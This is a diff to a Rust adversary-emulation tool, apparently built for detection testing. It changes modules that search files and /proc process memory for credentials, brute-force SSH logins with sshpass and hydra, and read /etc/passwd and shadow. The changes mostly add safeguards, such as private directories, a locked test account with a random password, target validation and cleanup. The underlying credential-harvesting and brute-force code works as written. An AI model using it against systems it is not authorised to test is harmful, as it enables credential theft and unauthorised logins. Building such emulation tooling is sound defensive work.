                             let (found, count, types) = search_file_for_credentials(
                                 Path::new(settings_path),
                                 &content,
@@ -2341,7 +2401,7 @@ impl AttackTechnique for CredentialsInFiles {
                         files_searched += 1;
                         writeln!(log, "Searching: {yml_path}").unwrap();
 
-                        if let Ok(content) = fs::read_to_string(yml_path) {
+                        if let Ok(content) = read_regular(Path::new(yml_path), SEARCH_LIMIT) {
                             let (found, count, types) = search_file_for_credentials(
                                 Path::new(yml_path),
                                 &content,
@@ -2403,7 +2463,7 @@ impl AttackTechnique for CredentialsInFiles {
                             files_searched += 1;
                             writeln!(log, "Searching: {config_path}").unwrap();
 
-                            if let Ok(content) = fs::read_to_string(config_path) {
+                            if let Ok(content) = read_regular(Path::new(config_path), SEARCH_LIMIT) {
                                 let (found, count, types) = search_file_for_credentials(
                                     Path::new(config_path),
                                     &content,
@@ -2468,7 +2528,7 @@ impl AttackTechnique for CredentialsInFiles {
                                 files_searched += 1;
                                 writeln!(log, "Searching: {docker_path}").unwrap();
 
-                                if let Ok(content) = fs::read_to_string(docker_path) {
+                                if let Ok(content) = read_regular(Path::new(docker_path), SEARCH_LIMIT) {
                                     let (found, count, types) = search_file_for_credentials(
                                         Path::new(docker_path),
                                         &content,
@@ -2523,7 +2583,7 @@ impl AttackTechnique for CredentialsInFiles {
                             let path = entry.path();
                             files_searched += 1;
 
-                            if let Ok(content) = fs::read_to_string(&path) {
+                            if let Ok(content) = read_regular(Path::new(&path), SEARCH_LIMIT) {
                                 let (found, count, types) =
                                     search_file_for_credentials(&path, &content, &mut log);
 
@@ -2585,7 +2645,7 @@ impl AttackTechnique for CredentialsInFiles {
                             files_searched += 1;
                             writeln!(log, "Searching: {config_path}").unwrap();
 
-                            if let Ok(content) = fs::read_to_string(config_path) {
+                            if let Ok(content) = read_regular(Path::new(config_path), SEARCH_LIMIT) {
                                 let (found, count, types) = search_file_for_credentials(
                                     Path::new(config_path),
                                     &content,
@@ -2624,8 +2684,9 @@ impl AttackTechnique for CredentialsInFiles {
             writeln!(log, "### 16. Database Dump Files (*.sql, *.dump, *.backup)").unwrap();
             search_locations.push("Database dumps (*.sql, *.dump, *.backup)".to_string());
 
-            // Search common locations for database dumps
-            let dump_search_dirs = vec!["/tmp", "/var/tmp", "/var/backups", "/home"];
+            // Search common locations for database dumps. /root is included
+            // since it's a common ad-hoc dump location for admin-run backups.
+            let dump_search_dirs = vec!["/tmp", "/var/tmp", "/var/backups", "/home", "/root"];
 
             for search_dir in &dump_search_dirs {
                 if Path::new(search_dir).exists() {
@@ -2656,7 +2717,7 @@ impl AttackTechnique for CredentialsInFiles {
                                 writeln!(log, "Searching: {dump_path}").unwrap();
 
                                 // Read first 100KB of dump file to check for credentials
-                                if let Ok(content) = fs::read_to_string(dump_path) {
+                                if let Ok(content) = read_regular(Path::new(dump_path), SEARCH_LIMIT) {
                                     let sample = content.chars().take(100000).collect::<String>();
 
                                     // Check for CREATE USER, PASSWORD, credentials in dumps
@@ -2752,11 +2813,11 @@ impl AttackTechnique for CredentialsInFiles {
                 .unwrap_or("dlp")
                 .to_string();
             let aws_stage =
-                format!("/tmp/signalbench_dlp_aws_{dlp_session}.txt");
+                format!("{stage_dir}/signalbench_dlp_aws_{dlp_session}.txt");
             let key_stage =
-                format!("/tmp/signalbench_dlp_privatekey_{dlp_session}.txt");
+                format!("{stage_dir}/signalbench_dlp_privatekey_{dlp_session}.txt");
             let conn_stage =
-                format!("/tmp/signalbench_dlp_connstr_{dlp_session}.txt");
+                format!("{stage_dir}/signalbench_dlp_connstr_{dlp_session}.txt");
             let mut dlp_artifacts: Vec<String> = Vec::new();
 
             // Source paths: /etc is always safe to grep, /home and /root are
@@ -2823,14 +2884,11 @@ impl AttackTechnique for CredentialsInFiles {
                 dlp_artifacts.len()
             );
 
-            let mut all_artifacts = vec![output_file];
-            all_artifacts.extend(dlp_artifacts);
-
             Ok(SimulationResult {
                 technique_id: self.info().id,
                 success: true,
                 message: success_message,
-                artifacts: all_artifacts,
+                artifacts: run.finish(),
                 cleanup_required: true,
             })
         })
@@ -2838,15 +2896,7 @@ impl AttackTechnique for CredentialsInFiles {
 
     fn cleanup<'a>(&'a self, artifacts: &'a [String]) -> CleanupFuture<'a> {
         Box::pin(async move {
-            for artifact in artifacts {
-                if Path::new(artifact).exists() {
-                    match fs::remove_file(artifact) {
-                        Ok(_) => info!("Removed artefact: {artifact}"),
-                        Err(e) => warn!("Failed to remove artefact {artifact}: {e}"),
-                    }
-                }
-            }
-            Ok(())
+            remove_artifacts(artifacts)
         })
     }
 }
@@ -2887,7 +2937,7 @@ impl AttackTechnique for ProcFilesystemCredentialDumping {
                     name: "max_regions".to_string(),
                     description: "Maximum number of memory regions to analyse per process".to_string(),
                     required: false,
-                    default: Some("10".to_string()),
+                    default: Some("25".to_string()),
                 },
                 TechniqueParameter {
                     name: "log_file".to_string(),
@@ -2901,6 +2951,7 @@ impl AttackTechnique for ProcFilesystemCredentialDumping {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["root or process owner".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
@@ -2929,15 +2980,13 @@ impl AttackTechnique for ProcFilesystemCredentialDumping {
             let max_regions = config
                 .parameters
                 .get("max_regions")
-                .unwrap_or(&"10".to_string())
+                .unwrap_or(&"25".to_string())
                 .parse::<usize>()
-                .unwrap_or(10);
+                .unwrap_or(25);
 
-            let log_file = config
-                .parameters
-                .get("log_file")
-                .unwrap_or(&"/tmp/signalbench_proc_dump.log".to_string())
-                .clone();
+            const DEFAULT_LOG: &str = "/tmp/signalbench_proc_dump.log";
+            const DUMP_DIR: &str = "/tmp/signalbench_proc_dumps";
+            let requested_log = param(config, "log_file");
 
             let session_id = Uuid::new_v4()
                 .to_string()
@@ -2945,30 +2994,31 @@ impl AttackTechnique for ProcFilesystemCredentialDumping {
                 .next()
                 .unwrap_or("signalbench")
                 .to_string();
-            let dump_dir = format!("/tmp/signalbench_proc_dumps_{session_id}");
 
             if dry_run {
                 info!("[DRY RUN] Would perform REAL memory analysis on /proc filesystem");
                 info!("[DRY RUN] Target processes: {target_processes}");
                 info!("[DRY RUN] Memory dump size per region: {memory_dump_size} bytes");
                 info!("[DRY RUN] Maximum memory regions per process: {max_regions}");
-                info!("[DRY RUN] Would create dumps in: {dump_dir}");
+                info!("[DRY RUN] Would create dumps in: {DUMP_DIR}_<random>");
                 return Ok(SimulationResult {
                     technique_id: self.info().id,
                     success: true,
                     message: format!("DRY RUN: Would analyse /proc filesystem for {max_processes} target processes"),
-                    artifacts: vec![log_file, dump_dir],
+                    artifacts: vec![
+                        requested_log.unwrap_or_else(|| DEFAULT_LOG.to_string()),
+                        format!("{DUMP_DIR}_<random>"),
+                    ],
                     cleanup_required: false,
                 });
             }
 
-            // Create dump directory
-            fs::create_dir_all(&dump_dir)
-                .map_err(|e| format!("Failed to create dump directory: {e}"))?;
-
-            // Create log file
-            let mut log_file_handle =
-                File::create(&log_file).map_err(|e| format!("Failed to create log file: {e}"))?;
+            // The dumps in a new 0700 directory (val110 PKC-06), the log 0600:
+            // it quotes the credentials found in other processes' memory
+            // (rc safety S8).
+            let mut run = RunFiles::new();
+            let dump_dir = run.dir(None, DUMP_DIR)?;
+            let (_, mut log_file_handle) = run.log(requested_log.as_deref(), DEFAULT_LOG)?;
 
             writeln!(
                 log_file_handle,
@@ -3395,7 +3445,7 @@ impl AttackTechnique for ProcFilesystemCredentialDumping {
                     "REAL memory analysis complete: {} processes scanned, {} memory regions analysed, {} credential patterns found",
                     found_processes.len(), total_regions_analysed, total_credentials_found
                 ),
-                artifacts: vec![log_file, dump_dir],
+                artifacts: run.finish(),
                 cleanup_required: true,
             })
         })
@@ -3403,27 +3453,27 @@ impl AttackTechnique for ProcFilesystemCredentialDumping {
 
     fn cleanup<'a>(&'a self, artifacts: &'a [String]) -> CleanupFuture<'a> {
         Box::pin(async move {
-            for artifact in artifacts {
-                if Path::new(artifact).exists() {
-                    if artifact.contains("signalbench_proc_dumps_") {
-                        // Remove dump directory and all contents
-                        if let Err(e) = fs::remove_dir_all(artifact) {
-                            warn!("Failed to remove dump directory {artifact}: {e}");
-                        } else {
-                            info!("Removed dump directory: {artifact}");
-                        }
-                    } else {
-                        // Remove single file
-                        if let Err(e) = fs::remove_file(artifact) {
-                            warn!("Failed to remove artifact {artifact}: {e}");
-                        } else {
-                            info!("Removed artifact: {artifact}");
-                        }
-                    }
-                }
-            }
-            Ok(())
+            remove_artifacts(artifacts)
         })
+    }
+}
+
+/// Run the hydra line in the run's private directory.  Stopped by a signal
+/// (its time limit, a Ctrl-C), or with workers that do not finish, hydra
+/// writes ./hydra.restore, with the password list in it: where signalbench
+/// was started, nobody would remove it.
+async fn run_hydra(line: &str, work_dir: &str) -> std::io::Result<std::process::Output> {
+    Command::new("bash").args(["-c", line]).current_dir(work_dir).limit(Duration::from_secs(60)).output().await
+}
+
+/// Whether `host` is a host's name or address and nothing more.
+fn plain_host(host: &str) -> Result<(), String> {
+    let name = |c: char| c.is_ascii_alphanumeric() || matches!(c, '.' | '-' | '_');
+    let v6 = host.split('%').next().unwrap_or(host).parse::<std::net::Ipv6Addr>().is_ok();
+    if v6 || (!host.is_empty() && !host.starts_with('-') && host.chars().all(name)) {
+        Ok(())
+    } else {
+        Err(format!("target_host must be a host name or an address, not {host:?}"))
     }
 }
 
@@ -3462,6 +3512,7 @@ impl AttackTechnique for SSHBruteForce {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["root (for full test user creation) or user (for existing user testing)".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
@@ -3482,6 +3533,15 @@ impl AttackTechnique for SSHBruteForce {
                 .get("target_port")
                 .unwrap_or(&"22".to_string())
                 .clone();
+            // Numbers and plain hosts only: ssh also takes a service's name
+            // for a port, and hydra a port in the host.
+            let port: u16 = target_port
+                .trim()
+                .parse()
+                .map_err(|_| format!("target_port must be 1-65535, not '{target_port}'"))?;
+            let (target_host, target_port) = (target_host.trim().to_string(), port.to_string());
+            plain_host(&target_host)?;
+            crate::techniques::refuse_sinkhole_ssh(&target_host, port).await?;
 
             let attempt_count = config
                 .parameters
@@ -3506,7 +3566,7 @@ impl AttackTechnique for SSHBruteForce {
                     technique_id: self.info().id,
                     success: true,
                     message: format!(
-                        "DRY RUN: Would perform REAL SSH brute force with {attempt_count} attempts"
+                        "DRY RUN: Would perform REAL SSH brute force against {target_host}:{target_port} with {attempt_count} attempts"
                     ),
                     artifacts: vec![log_file, artifact_file],
                     cleanup_required: false,
@@ -3514,8 +3574,9 @@ impl AttackTechnique for SSHBruteForce {
             }
 
             // Create log file
-            let mut log =
-                File::create(&log_file).map_err(|e| format!("Failed to create log file: {e}"))?;
+            let mut run = RunFiles::new();
+            let work_dir = run.dir(None, "/tmp/signalbench_brute_force")?;
+            let (log_file, mut log) = run.log(None, &log_file)?;
 
             writeln!(log, "=== SignalBench SSH Brute Force ===").unwrap();
             writeln!(log, "Timestamp: {}", chrono::Local::now()).unwrap();
@@ -3525,19 +3586,49 @@ impl AttackTechnique for SSHBruteForce {
             writeln!(log, "Running as root: {is_root}").unwrap();
             writeln!(log).unwrap();
 
-            let artifacts = vec![log_file.clone(), artifact_file.clone()];
             let mut user_created = false;
             let test_username: String;
+            let mut shadow_backups: Option<String> = None;
 
             // Create temporary test user if root
             if is_root {
                 test_username = "signalbench_brute_test".to_string();
-                let test_password = "SignalBench_TestPass_2024!";
+                // A random password, and the account locked (val110 9.3: a
+                // fixed published password made it an SSH login for the run).
+                let test_password = random_account_password();
 
                 info!("Running as root - creating temporary test user: {test_username}");
                 writeln!(log, "## Creating Temporary Test User").unwrap();
                 writeln!(log, "Username: {test_username}").unwrap();
                 writeln!(log).unwrap();
+
+                // shadow-utils rewrites its /etc/*- backups on every account
+                // command; save them so cleanup can put them back.
+                match save_shadow_backups(SHADOW_UTILS_BACKUPS) {
+                    Ok(dir) => shadow_backups = Some(dir),
+                    Err(e) => warn!("Could not save the /etc/*- shadow-utils backups: {e}"),
+                }
+
+                // What cleanup must undo is on disk before the account is
+                // made: an error or a signal from here on still removes it.
+                let recorded = run.write(
+                    &artifact_file,
+                    serde_json::json!({
+                        "session_id": session_id,
+                        "user_created": true,
+                        "test_username": test_username,
+                        "shadow_backups_dir": shadow_backups,
+                    })
+                    .to_string()
+                    .as_bytes(),
+                );
+                if let Err(e) = recorded {
+                    // Nothing made yet but the saved backups, which hold hashes
+                    let saved = shadow_backups.as_deref().map_or(Ok(()), put_back_shadow_backups);
+                    return Err(undo(e, async { saved }).await);
+                }
+                let record = [artifact_file.clone()];
+                run.before_a_change();
 
                 // Check if user already exists
                 let existing_user_check = Command::new("id").arg(&test_username).output().await;
@@ -3545,44 +3636,51 @@ impl AttackTechnique for SSHBruteForce {
                 if existing_user_check.is_ok() && existing_user_check.unwrap().status.success() {
                     warn!("User {test_username} already exists - removing first");
                     writeln!(log, "Warning: User already exists - removing first").unwrap();
-                    let _ = Command::new("userdel")
+                    let _ = Command::whole("userdel")
                         .args(["-r", &test_username])
                         .output()
                         .await;
                 }
 
-                // Create user with useradd
-                let useradd_output = Command::new("useradd")
-                    .args(["-m", "-s", "/bin/bash", &test_username])
-                    .output()
-                    .await
-                    .map_err(|e| format!("Failed to execute useradd: {e}"))?;
+                // Create user with useradd, under a uid no process has
+                let created = match unused_uid(&AccountTools::system()).await.map(|uid| uid.to_string()) {
+                    Ok(uid) => match Command::whole("useradd")
+                        .args(["-m", "-s", "/bin/bash", "-u", &uid, &test_username])
+                        .output()
+                        .await
+                    {
+                        Ok(out) if out.status.success() => Ok(()),
+                        Ok(out) => Err(String::from_utf8_lossy(&out.stderr).trim().to_string()),
+                        Err(e) => Err(e.to_string()),
+                    },
+                    Err(e) => Err(e),
+                };
 
-                if !useradd_output.status.success() {
-                    let stderr = String::from_utf8_lossy(&useradd_output.stderr);
-                    writeln!(log, "useradd failed: {stderr}").unwrap();
-                    return Err(format!("Failed to create test user: {stderr}"));
+                if let Err(e) = created {
+                    writeln!(log, "useradd failed: {e}").unwrap();
+                    // A useradd cut short may have made part of the account
+                    let e = format!("Failed to create test user: {e}");
+                    let tools = AccountTools::system();
+                    return Err(undo(e, ssh_brute_force_cleanup(&tools, &record)).await);
                 }
 
                 writeln!(log, "User created successfully with useradd").unwrap();
                 user_created = true;
 
-                // Set password with chpasswd
-                let chpasswd_output = Command::new("chpasswd")
-                    .stdin(std::process::Stdio::piped())
-                    .spawn();
-
-                if let Ok(mut child) = chpasswd_output {
-                    if let Some(mut stdin) = child.stdin.take() {
-                        let _ = stdin
-                            .write_all(format!("{test_username}:{test_password}\n").as_bytes())
-                            .await;
+                // Set the random password (chpasswd) and lock the account at
+                // once; if that fails the helper removes the account.
+                let tools = AccountTools::system();
+                match set_password_and_lock(&tools, &test_username, &test_password).await {
+                    Ok(()) => {
+                        writeln!(log, "Password set (random) with chpasswd; account locked (usermod -L)").unwrap();
                     }
-                    let _ = child.wait().await;
-                    writeln!(log, "Password set successfully with chpasswd").unwrap();
-                } else {
-                    warn!("Failed to set password with chpasswd");
-                    writeln!(log, "Warning: Failed to set password with chpasswd").unwrap();
+                    Err(e) => {
+                        warn!("Test user {test_username}: {e}");
+                        writeln!(log, "Warning: {e}").unwrap();
+                        // Still there only if the removal failed: cleanup tries again.
+                        user_created =
+                            account_listed(&tools.passwd_file, &test_username).unwrap_or(true);
+                    }
                 }
 
                 // Verify user creation
@@ -3659,6 +3757,33 @@ impl AttackTechnique for SSHBruteForce {
             let mut successful_attempts = 0;
             let mut failed_attempts = 0;
             let mut timing_data = Vec::new();
+            // Attempts that reached an SSH server's password check: only these
+            // can leave a "Failed password" line (val110 PKC-18).
+            let mut auth_failures = 0usize;
+
+            // Is anything listening? With no SSH server nothing can reach an
+            // auth log, whatever the attempt count.
+            let ssh_reachable = tokio::time::timeout(
+                Duration::from_secs(3),
+                tokio::net::TcpStream::connect(format!("{target_host}:{target_port}")),
+            )
+            .await
+            .map(|r| r.is_ok())
+            .unwrap_or(false);
+            if !ssh_reachable {
+                warn!("No SSH server accepting connections on {target_host}:{target_port}");
+                writeln!(log, "No SSH server accepting on {target_host}:{target_port}").unwrap();
+            }
+
+            // Without sshpass, ssh is given the password through a tiny askpass
+            // helper (SSH_ASKPASS_REQUIRE=force) so real password attempts are
+            // made; PasswordAuthentication=no offered none at all.
+            let askpass = {
+                let path = format!("{work_dir}/askpass");
+                run.script(&path, "#!/bin/sh\nprintf '%s\\n' \"$SIGNALBENCH_ASKPASS_PASSWORD\"\n")
+                    .ok()
+                    .map(|_| path)
+            };
 
             for (idx, password) in password_attempts.iter().take(attempt_count).enumerate() {
                 let attempt_num = idx + 1;
@@ -3676,97 +3801,73 @@ impl AttackTechnique for SSHBruteForce {
 
                 // Use sshpass to attempt SSH authentication
                 // This will generate REAL failed authentication entries in auth.log
-                let ssh_attempt = Command::new("sshpass")
-                    .args([
-                        "-p",
-                        password,
-                        "ssh",
-                        "-o",
-                        "StrictHostKeyChecking=no",
-                        "-o",
-                        "UserKnownHostsFile=/dev/null",
-                        "-o",
-                        "ConnectTimeout=5",
-                        "-o",
-                        "NumberOfPasswordPrompts=1",
-                        "-p",
-                        &target_port,
-                        &format!("{attempt_user}@{target_host}"),
-                        "echo",
-                        "test",
-                    ])
+                let target = format!("{attempt_user}@{target_host}");
+                let mut attempt = Command::new("sshpass")
+                    .args(["-p", password, "ssh"])
+                    .args(SSH_PASSWORD_ONLY)
+                    .args(["-p", &target_port, &target, "echo", "test"])
+                    .limit(Duration::from_secs(20))
+                    .current_dir(&work_dir)
                     .output()
                     .await;
 
+                if matches!(&attempt, Err(e) if e.kind() == std::io::ErrorKind::NotFound) {
+                    // sshpass not available - fallback to direct SSH
+                    warn!("sshpass not available, using direct SSH");
+                    writeln!(log, "  sshpass not available - using direct SSH").unwrap();
+
+                    let mut fallback = Command::new("ssh");
+                    fallback
+                        .limit(Duration::from_secs(20))
+                        .current_dir(&work_dir)
+                        .args(SSH_PASSWORD_ONLY)
+                        .args(["-p", &target_port, &target, "echo", "test"])
+                        .stdin(std::process::Stdio::null());
+                    if let Some(helper) = &askpass {
+                        fallback
+                            .env("SSH_ASKPASS", helper)
+                            .env("SSH_ASKPASS_REQUIRE", "force")
+                            .env("DISPLAY", ":0")
+                            .env("SIGNALBENCH_ASKPASS_PASSWORD", password);
+                    } else {
+                        fallback.args(["-o", "BatchMode=yes"]);
+                    }
+                    attempt = fallback.output().await;
+                }
+
                 let elapsed = start_time.elapsed();
                 let elapsed_ms = elapsed.as_millis();
+                let success = attempt.as_ref().is_ok_and(|o| o.status.success());
+                timing_data.push((attempt_num, password.to_string(), elapsed_ms, success));
 
-                match ssh_attempt {
+                match attempt {
+                    Ok(_) if success => {
+                        successful_attempts += 1;
+                        writeln!(log, "  Result: SUCCESS (unexpected!)").unwrap();
+                        warn!("SSH authentication succeeded (unexpected): {password}");
+                    }
                     Ok(output) => {
-                        let success = output.status.success();
-                        timing_data.push((attempt_num, password.to_string(), elapsed_ms, success));
-
-                        if success {
-                            successful_attempts += 1;
-                            writeln!(log, "  Result: SUCCESS (unexpected!)").unwrap();
-                            writeln!(log, "  Response time: {elapsed_ms}ms").unwrap();
-                            warn!("SSH authentication succeeded (unexpected): {password}");
-                        } else {
-                            failed_attempts += 1;
-                            let stderr = String::from_utf8_lossy(&output.stderr);
-                            writeln!(log, "  Result: FAILED").unwrap();
-                            writeln!(log, "  Response time: {elapsed_ms}ms").unwrap();
-                            writeln!(
-                                log,
-                                "  Error: {}",
-                                stderr.lines().next().unwrap_or("Unknown error")
-                            )
-                            .unwrap();
+                        failed_attempts += 1;
+                        let stderr = String::from_utf8_lossy(&output.stderr);
+                        if ssh_attempt_reached_auth(output.status.code(), &stderr) {
+                            auth_failures += 1;
                         }
+                        writeln!(log, "  Result: FAILED").unwrap();
+                        writeln!(
+                            log,
+                            "  Error: {}",
+                            stderr.lines().next().unwrap_or("Unknown error")
+                        )
+                        .unwrap();
                     }
                     Err(e) => {
-                        // sshpass not available - fallback to direct SSH
-                        warn!("sshpass not available, using direct SSH: {e}");
-                        writeln!(log, "  sshpass not available - using direct SSH").unwrap();
-
-                        let fallback_attempt = Command::new("ssh")
-                            .args([
-                                "-o",
-                                "StrictHostKeyChecking=no",
-                                "-o",
-                                "UserKnownHostsFile=/dev/null",
-                                "-o",
-                                "ConnectTimeout=5",
-                                "-o",
-                                "PasswordAuthentication=no",
-                                "-p",
-                                &target_port,
-                                &format!("{attempt_user}@{target_host}"),
-                                "echo",
-                                "test",
-                            ])
-                            .output()
-                            .await;
-
-                        if let Ok(_output) = fallback_attempt {
-                            failed_attempts += 1;
-                            timing_data.push((
-                                attempt_num,
-                                password.to_string(),
-                                elapsed_ms,
-                                false,
-                            ));
-                            writeln!(
-                                log,
-                                "  Result: FAILED (password auth disabled or not accepted)"
-                            )
-                            .unwrap();
-                            writeln!(log, "  Response time: {elapsed_ms}ms").unwrap();
-                        } else {
-                            writeln!(log, "  Result: CONNECTION FAILED").unwrap();
-                        }
+                        // Stopped at its limit or by a signal, or no ssh
+                        failed_attempts += 1;
+                        warn!("SSH attempt {attempt_num} not completed: {e}");
+                        writeln!(log, "  Result: NOT COMPLETED ({e})").unwrap();
                     }
                 }
+                writeln!(log, "  Response time: {elapsed_ms}ms").unwrap();
 
                 writeln!(log).unwrap();
 
@@ -3775,7 +3876,7 @@ impl AttackTechnique for SSHBruteForce {
                 sleep(Duration::from_millis(100)).await;
             }
 
-            // Hydra is invoked once, below, via the shell (utils::shell_attempt)
+            // Hydra is invoked once, below, via the shell
             // so its argv IoC survives even when the binary is absent. The
             // previous which-gated invocation here was redundant and silently
             // produced nothing when hydra was missing, so it has been removed.
@@ -3830,18 +3931,18 @@ impl AttackTechnique for SSHBruteForce {
             info!("Attempting hydra execution for maximum process tree visibility...");
 
             // Create password list file for hydra
-            let password_file = format!("/tmp/signalbench_passwords_{session_id}.txt");
-            if let Ok(mut pf) = File::create(&password_file) {
-                for pwd in password_attempts.iter().take(attempt_count) {
-                    writeln!(pf, "{pwd}").unwrap();
-                }
+            let password_file = format!("{work_dir}/signalbench_passwords_{session_id}.txt");
+            let list: String =
+                password_attempts.iter().take(attempt_count).map(|p| format!("{p}\n")).collect();
+            if let Err(e) = run.write(&password_file, list.as_bytes()) {
+                warn!("hydra's password list: {e}");
             }
 
             // Execute hydra with visible arguments - highly detectable.
             // Routed through the shell so the hydra argv (the IoC EDR
             // brute-force-tool rules match) is still emitted when the binary is
             // absent — bash spawns and exits 127 rather than ENOENT/no process.
-            let hydra_output = crate::utils::shell_attempt(&[
+            let hydra_line = crate::utils::shell_line(&[
                 "hydra",
                 "-l",
                 &test_username,
@@ -3854,9 +3955,8 @@ impl AttackTechnique for SSHBruteForce {
                 "-f",
                 "-V",
                 &format!("ssh://{target_host}"),
-            ])
-            .output()
-            .await;
+            ]);
+            let hydra_output = run_hydra(&hydra_line, &work_dir).await;
 
             match hydra_output {
                 Ok(output) => {
@@ -3886,8 +3986,6 @@ impl AttackTechnique for SSHBruteForce {
                 }
             }
 
-            // Clean up password file
-            let _ = fs::remove_file(&password_file);
             writeln!(log).unwrap();
 
             // Write summary
@@ -3934,16 +4032,25 @@ impl AttackTechnique for SSHBruteForce {
                 "timestamp": chrono::Local::now().to_rfc3339(),
                 "user_created": user_created,
                 "test_username": test_username,
+                "shadow_backups_dir": shadow_backups,
                 "target_host": target_host,
                 "target_port": target_port,
                 "attempt_count": attempt_count,
                 "failed_attempts": failed_attempts,
                 "successful_attempts": successful_attempts,
-                "artifacts": artifacts.clone()
             });
 
-            fs::write(&artifact_file, artifacts_json.to_string())
-                .map_err(|e| format!("Failed to write artifacts file: {e}"))?;
+            // The full record, in place of the first in one rename; that
+            // one is enough for cleanup should this fail.
+            let _ = fs::remove_file(format!("{artifact_file}.new"));
+            let recorded = run
+                .write(&format!("{artifact_file}.new"), artifacts_json.to_string().as_bytes())
+                .and_then(|()| {
+                    fs::rename(format!("{artifact_file}.new"), &artifact_file).map_err(|e| e.to_string())
+                });
+            if let Err(e) = recorded {
+                warn!("Run record not completed: {e}");
+            }
 
             info!("SSH brute force complete:");
             info!("  - Test user: {test_username}");
@@ -3958,10 +4065,22 @@ impl AttackTechnique for SSHBruteForce {
             Ok(SimulationResult {
                 technique_id: self.info().id,
                 success: true,
-                message: format!(
-                    "REAL SSH brute force complete against {target_host}:{target_port} - {attempt_count} attempts ({failed_attempts} failed, {successful_attempts} successful) - {failed_attempts} auth.log entries generated"
+                message: brute_force_message(
+                    &target_host,
+                    &target_port,
+                    attempt_count,
+                    failed_attempts,
+                    successful_attempts,
+                    ssh_reachable,
+                    auth_failures,
                 ),
-                artifacts,
+                artifacts: {
+                    let mut artifacts = run.finish();
+                    if !artifacts.contains(&artifact_file) {
+                        artifacts.insert(0, artifact_file);
+                    }
+                    artifacts
+                },
                 cleanup_required: true,
             })
         })
@@ -3970,72 +4089,81 @@ impl AttackTechnique for SSHBruteForce {
     fn cleanup<'a>(&'a self, artifacts: &'a [String]) -> CleanupFuture<'a> {
         Box::pin(async move {
             info!("Starting SSH brute force cleanup...");
-
-            // Read artifacts JSON to get user creation info
-            let artifact_file = artifacts.iter().find(|a| a.contains("_artifacts.json"));
-            let mut user_to_delete = None;
-
-            if let Some(artifact_path) = artifact_file {
-                if let Ok(content) = fs::read_to_string(artifact_path) {
-                    if let Ok(json) = serde_json::from_str::<serde_json::Value>(&content) {
-                        if json["user_created"].as_bool().unwrap_or(false) {
-                            user_to_delete = json["test_username"].as_str().map(|s| s.to_string());
-                        }
-                    }
-                }
-            }
-
-            // Delete test user if it was created
-            if let Some(username) = user_to_delete {
-                info!("Removing temporary test user: {username}");
-
-                let userdel_output = Command::new("userdel")
-                    .args(["-r", &username])
-                    .output()
-                    .await;
-
-                match userdel_output {
-                    Ok(output) => {
-                        if output.status.success() {
-                            info!("Successfully removed user: {username}");
-                        } else {
-                            let stderr = String::from_utf8_lossy(&output.stderr);
-                            warn!("Failed to remove user {username}: {stderr}");
-                        }
-                    }
-                    Err(e) => {
-                        warn!("Failed to execute userdel for {username}: {e}");
-                    }
-                }
-
-                // Verify user removal
-                let verify_output = Command::new("grep")
-                    .args([&username, "/etc/passwd"])
-                    .output()
-                    .await;
-
-                if let Ok(output) = verify_output {
-                    if output.status.success() {
-                        warn!("User {username} still exists in /etc/passwd after deletion attempt");
-                    } else {
-                        info!("Verified user {username} removed from /etc/passwd");
-                    }
-                }
-            }
-
-            // Remove artifact files
-            for artifact in artifacts {
-                if Path::new(artifact).exists() {
-                    match fs::remove_file(artifact) {
-                        Ok(_) => info!("Removed artifact: {artifact}"),
-                        Err(e) => warn!("Failed to remove artifact {artifact}: {e}"),
-                    }
-                }
-            }
-
-            info!("SSH brute force cleanup complete");
-            Ok(())
+            ssh_brute_force_cleanup(&AccountTools::system(), artifacts).await
         })
+    }
+}
+
+/// T1110.002's cleanup with its tools given (tests use stand-ins): the test
+/// user removed and checked, the /etc/*- backups put back, the files
+/// removed.  Every step runs; any that failed makes it an Err (val110 G-1:
+/// "still exists in /etc/passwd" was only a warning).
+pub async fn ssh_brute_force_cleanup(
+    tools: &AccountTools,
+    artifacts: &[String],
+) -> Result<(), String> {
+    let mut problems = Vec::new();
+
+    // Read artifacts JSON to get user creation info
+    let artifact_file = artifacts.iter().find(|a| a.ends_with("_artifacts.json"));
+    let mut user_to_delete = None;
+    let mut shadow_backups = None;
+
+    if let Some(artifact_path) = artifact_file {
+        match fs::read_to_string(artifact_path)
+            .map_err(|e| e.to_string())
+            .and_then(|c| serde_json::from_str::<serde_json::Value>(&c).map_err(|e| e.to_string()))
+        {
+            Ok(json) => {
+                if json["user_created"].as_bool().unwrap_or(false) {
+                    user_to_delete = json["test_username"].as_str().map(|s| s.to_string());
+                }
+                shadow_backups = json["shadow_backups_dir"].as_str().map(|s| s.to_string());
+            }
+            // Without it, a test user would be left unseen.
+            Err(e) => problems.push(format!("cannot read {artifact_path}: {e}")),
+        }
+    }
+
+    // Delete test user if it was created
+    if let Some(username) = user_to_delete {
+        info!("Removing temporary test user: {username}");
+        match remove_account(tools, &username).await {
+            Ok(()) => info!("Verified user {username} removed from /etc/passwd"),
+            Err(e) => {
+                warn!("[FAIL] {e}");
+                problems.push(e);
+            }
+        }
+    }
+
+    // Then put shadow-utils' backup files back as they were
+    if let Some(dir) = shadow_backups {
+        match put_back_shadow_backups(&dir) {
+            Ok(()) => info!("[OK] Restored /etc/*- shadow-utils backups"),
+            Err(e) => {
+                warn!("[FAIL] Shadow-utils backup restore: {e}");
+                problems.push(format!("shadow-utils backups: {e}"));
+            }
+        }
+    }
+
+    // Remove artifact files -- but the record of an account still there
+    if problems.is_empty() {
+        if let Err(e) = remove_artifacts(artifacts) {
+            problems.push(e);
+        }
+    } else {
+        let rest: Vec<String> =
+            artifacts.iter().filter(|a| Some(*a) != artifact_file).cloned().collect();
+        let _ = remove_artifacts(&rest);
+    }
+
+    info!("SSH brute force cleanup complete");
+    if problems.is_empty() {
+        Ok(())
+    } else {
+        Err(problems.join("; "))
     }
 }
 
@@ -4068,18 +4196,14 @@ impl AttackTechnique for EtcPasswdShadow {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["user (root for shadow)".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
     fn execute<'a>(&'a self, config: &'a TechniqueConfig, dry_run: bool) -> ExecuteFuture<'a> {
         Box::pin(async move {
-            use tokio::process::Command;
-
-            let output_file = config
-                .parameters
-                .get("output_file")
-                .unwrap_or(&"/tmp/signalbench_passwd_shadow_report.json".to_string())
-                .clone();
